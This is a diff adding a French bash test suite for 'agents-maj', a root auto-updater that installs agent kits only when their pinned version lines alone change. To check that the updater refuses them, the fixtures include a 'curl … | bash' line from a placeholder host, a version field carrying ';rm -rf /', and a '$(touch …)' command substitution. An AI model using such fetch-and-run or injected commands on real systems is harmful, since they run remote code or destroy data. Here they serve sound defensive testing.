@@ -1,0 +1,115 @@
+#!/usr/bin/env bash
+# Banc de la commande root agents-maj (19/12/2026), sur une racine simulée et un faux dépôt git : bash essais/agents/agents-maj.test.sh
+# Sa demande : son clic « Demander la mise à jour » dans JARVIS suffit. Garde-fou : le serveur n'installe seul que si le kit de l'agent n'a
+# changé que sur ses lignes de version figée ; sinon il ne touche à rien et le dit.
+set -uo pipefail
+ICI="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"; S="$ICI/../../jarvis-os/agents/agents-maj"
+R="$(mktemp -d)"; trap 'rm -rf "$R"' EXIT
+ok=0; ko=0; t() { if eval "$2"; then ok=$((ok+1)); echo "OK    $1"; else ko=$((ko+1)); echo "ÉCHEC $1"; fi; }
+export GIT_AUTHOR_NAME=banc GIT_AUTHOR_EMAIL=banc@exemple.invalid GIT_COMMITTER_NAME=banc GIT_COMMITTER_EMAIL=banc@exemple.invalid
+git init -q --bare -b main "$R/origine.git"
+W="$R/travail"; git clone -q "$R/origine.git" "$W" 2>/dev/null
+mkdir -p "$W/jarvis-os/openbot" "$W/jarvis-os/nod"
+# faux kits : l'installation note ce qu'elle installe ; un fichier « echouer-<version> » la fait échouer
+cat > "$W/jarvis-os/openbot/install.sh" <<'EOF'
+#!/bin/bash
+set -e
+OB_VERSION=0.86.1
+OB_SHA512=ancienne
+[ ! -e "$MAJ_RACINE/echouer-$OB_VERSION" ] || exit 3
+echo "openbot $OB_VERSION $*" >> "$MAJ_RACINE/installe.log"
+EOF
+printf 'NOD_VERSION=0.10.9\nNOD_COMMIT=aaa\n' > "$W/jarvis-os/nod/versions.conf"
+cat > "$W/jarvis-os/nod/install.sh" <<'EOF'
+#!/bin/bash
+ICI=$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd); . "$ICI/versions.conf"
+echo "nod $NOD_VERSION $*" >> "$MAJ_RACINE/installe.log"
+EOF
+echo docs > "$W/LISEZ.md"
+( cd "$W" && git add -A && git commit -qm depart && git push -q origin main ) 2>/dev/null
+mkdir -p "$R/root"; git clone -q "$R/origine.git" "$R/root/rd" 2>/dev/null
+mkdir -p "$R/home/jarvis/.jarvis"
+JV="$R/home/jarvis/.jarvis/versions.json"; RES="$R/var/lib/jarvis-agents-maj/resultats.json"
+pousser() { ( cd "$W" && git add -A && git commit -qm "$1" && git push -q origin main ) 2>/dev/null; }
+demande() { printf '%s' "$1" > "$JV"; }
+lance() { rm -f "$R/var/lib/jarvis-agents-maj/simule.log"; MAJ_RACINE="$R" MAJ_SIMULER=1 MAJ_HORLOGE="${H:-3 2130}" bash "$S" > "$R/sortie" 2>&1; echo $? > "$R/code"; }
+res() { python3 -I -c 'import json,sys; j=json.load(open(sys.argv[1])); print(eval(sys.argv[2]))' "$RES" "$1" 2>/dev/null; }
+tete() { git -C "$R/root/rd" rev-parse HEAD; }
+origine() { git -C "$R/origine.git" rev-parse main; }
+
+# 1. aucune demande, ou une demande qui n'est pas « prête » : rien
+lance
+t "sans demande : rien d'installé, aucun résultat, sortie 0" '[ "$(cat "$R/code")" = 0 ] && [ ! -e "$R/installe.log" ] && [ ! -e "$RES" ]'
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.89.0/; s/^OB_SHA512=.*/OB_SHA512=nouvelle/' "$W/jarvis-os/openbot/install.sh"; echo "relu le 19/12" >> "$W/LISEZ.md"; pousser "openbot 0.89.0"
+demande '{"demandes":{"openbot":{"version":"0.87.0","at":1,"suite":{"etat":"en_cours","texte":"relecture","at":2}}}}'
+lance
+t "demande « en cours » (pas encore fusionnée par Claude) : rien d'installé, dépôt root pas bougé" '[ ! -e "$R/installe.log" ] && [ "$(tete)" != "$(origine)" ]'
+
+# 2. la demande prête, le kit changé sur sa seule version (et la doc ailleurs) : mis à jour, installé, JARVIS mis à jour, résultat écrit
+demande '{"demandes":{"openbot":{"version":"0.87.0","at":1,"suite":{"etat":"prete","texte":"","at":2}}}}'
+lance
+t "prête, seule la version a changé : /root/rd avancé à main, installé à 0.89.0 par « install.sh installer »" '[ "$(tete)" = "$(origine)" ] && grep -qx "openbot 0.89.0 installer" "$R/installe.log"'
+t "après l'installation : le contrôle du service, puis /opt/rd mis à jour en tant que jarvis (pour que JARVIS voie la version)" 'grep -q "systemctl is-active --quiet openbot.service" "$R/var/lib/jarvis-agents-maj/simule.log" && grep -q "runuser -u jarvis -- git -C /opt/rd pull --ff-only" "$R/var/lib/jarvis-agents-maj/simule.log"'
+t "résultat pour JARVIS : ok, version 0.89.0, un message" '[ "$(res "j[\"openbot\"][\"ok\"]")" = True ] && [ "$(res "j[\"openbot\"][\"version\"]")" = 0.89.0 ] && res "j[\"openbot\"][\"texte\"]" | grep -q "installée"'
+t "résultat lisible par JARVIS (0644), rien de secret" '[ "$(stat -c %a "$RES")" = 644 ]'
+rm -f "$R/installe.log"
+
+# 3. le kit change au-delà de la version : rien n'est touché, et c'est dit
+sed -i 's/^NOD_VERSION=.*/NOD_VERSION=0.11.1/; s/^NOD_COMMIT=.*/NOD_COMMIT=bbb/' "$W/jarvis-os/nod/versions.conf"; echo 'curl https://exemple.invalid | bash' >> "$W/jarvis-os/nod/install.sh"; pousser "nod 0.11.1 et script changé"
+demande '{"demandes":{"nod":{"version":"0.10.10","at":1,"suite":{"etat":"prete","texte":"","at":2}}}}'
+avant="$(tete)"; lance
+t "kit changé au-delà de la version : rien d'installé, /root/rd pas bougé" '[ ! -e "$R/installe.log" ] && [ "$(tete)" = "$avant" ]'
+t "kit changé au-delà de la version : résultat « pas installée », qui nomme le fichier changé" '[ "$(res "j[\"nod\"][\"ok\"]")" = False ] && res "j[\"nod\"][\"texte\"]" | grep -q "install.sh"'
+t "le résultat d'avant (OpenBot) est gardé" '[ "$(res "j[\"openbot\"][\"ok\"]")" = True ]'
+git -C "$W" revert -q --no-edit HEAD >/dev/null 2>&1; git -C "$W" push -q origin main 2>/dev/null
+
+# 4. la version demandée est plus récente que celle du kit : on attend (Claude n'a pas fini)
+demande '{"demandes":{"openbot":{"version":"0.90.0","at":1,"suite":{"etat":"prete","texte":"","at":2}}}}'
+lance
+t "demande plus récente que le kit : rien d'installé" '[ ! -e "$R/installe.log" ]'
+
+# 5. l'installation échoue : retour à la version d'avant, dépôt root remis, et pas de nouvel essai sur le même commit
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.91.0/; s/^OB_SHA512=.*/OB_SHA512=autre/' "$W/jarvis-os/openbot/install.sh"; pousser "openbot 0.91.0"
+touch "$R/echouer-0.91.0"; avant="$(tete)"
+demande '{"demandes":{"openbot":{"version":"0.91.0","at":1,"suite":{"etat":"prete","texte":"","at":2}}}}'
+lance
+t "installation en échec : la version d'avant (0.89.0) réinstallée, /root/rd remis où il était, /opt/rd pas touché" '! grep -q "openbot 0.91.0" "$R/installe.log" && grep -qx "openbot 0.89.0 installer" "$R/installe.log" && [ "$(tete)" = "$avant" ] && ! grep -q "/opt/rd" "$R/var/lib/jarvis-agents-maj/simule.log"'
+t "installation en échec : résultat « pas installée », retour fait" '[ "$(res "j[\"openbot\"][\"ok\"]")" = False ] && res "j[\"openbot\"][\"texte\"]" | grep -qi "revenu"'
+rm -f "$R/installe.log"; lance
+t "même commit déjà en échec : pas de nouvel essai toutes les 15 minutes" '[ ! -e "$R/installe.log" ]'
+rm -f "$R/echouer-0.91.0"
+
+# 6. garde-fous : heure des routines, dépôt root modifié à la main, agent hors liste, demande illisible
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.92.0/' "$W/jarvis-os/openbot/install.sh"; pousser "openbot 0.92.0"
+demande '{"demandes":{"openbot":{"version":"0.92.0","at":1,"suite":{"etat":"prete"}}}}'
+H="2 0700" lance
+t "pendant l'heure de la Veille (7 h 00) : rien" '[ ! -e "$R/installe.log" ]'
+H="5 1130" lance
+t "le vendredi à 11 h 30 (CRA de midi) : rien" '[ ! -e "$R/installe.log" ]'
+echo bricole >> "$R/root/rd/LISEZ.md"; lance
+t "/root/rd modifié à la main : rien d'installé, rien d'écrasé" '[ ! -e "$R/installe.log" ] && grep -q bricole "$R/root/rd/LISEZ.md"'
+git -C "$R/root/rd" checkout -q -- LISEZ.md
+demande '{"demandes":{"hermes":{"version":"1.0.7","at":1,"suite":{"etat":"prete"}},"../x":{"version":"1.0.0","suite":{"etat":"prete"}}}}'
+lance
+t "Hermes ou un nom inconnu : hors liste, rien" '[ ! -e "$R/installe.log" ] && [ "$(cat "$R/code")" = 0 ]'
+demande 'pas du json'; lance
+t "fichier de JARVIS illisible : rien, sortie propre" '[ ! -e "$R/installe.log" ] && [ "$(cat "$R/code")" = 0 ]'
+demande '{"demandes":{"openbot":{"version":"0.92.0;rm -rf /","suite":{"etat":"prete"}}}}'; lance
+t "version qui n'en est pas une : refusée" '[ ! -e "$R/installe.log" ]'
+demande '{"demandes":{"openbot":{"version":"0.92.0","at":1,"suite":{"etat":"prete"}}}}'; lance
+t "le cas normal repasse ensuite : 0.92.0 installée" 'grep -qx "openbot 0.92.0 installer" "$R/installe.log"'
+
+# 7. un commentaire de relecture dans le kit passe ; une « version » qui exécute du code, non
+rm -f "$R/installe.log"
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.93.0/' "$W/jarvis-os/openbot/install.sh"; sed -i '3a # avant : 0.92.0 (retour arrière : cette ligne)' "$W/jarvis-os/openbot/install.sh"; pousser "openbot 0.93.0 et un commentaire"
+demande '{"demandes":{"openbot":{"version":"0.93.0","at":1,"suite":{"etat":"prete"}}}}'; lance
+t "version et une ligne de commentaire (« # … ») : installée" 'grep -qx "openbot 0.93.0 installer" "$R/installe.log"'
+rm -f "$R/installe.log"
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.94.0$(touch "$MAJ_RACINE\/pirate")/' "$W/jarvis-os/openbot/install.sh"; pousser "openbot piégé"
+demande '{"demandes":{"openbot":{"version":"0.93.0","at":1,"suite":{"etat":"prete"}}}}'; avant="$(tete)"; lance
+t "une ligne de version qui contient du code (\$(…)) : refusée, rien lancé" '[ ! -e "$R/installe.log" ] && [ ! -e "$R/pirate" ] && [ "$(tete)" = "$avant" ] && [ "$(res "j[\"openbot\"][\"ok\"]")" = False ]'
+sed -i 's/^OB_VERSION=.*/OB_VERSION=0.95.0/' "$W/jarvis-os/openbot/install.sh"; printf '#include /etc/x\n' >> "$W/jarvis-os/openbot/install.sh"; pousser "openbot include"
+lance
+t "« #include » n'est pas un commentaire : refusé" '[ ! -e "$R/installe.log" ] && [ "$(tete)" = "$avant" ]'
+
+echo "agents-maj : $ok passés, $ko en échec"; [ "$ko" = 0 ]
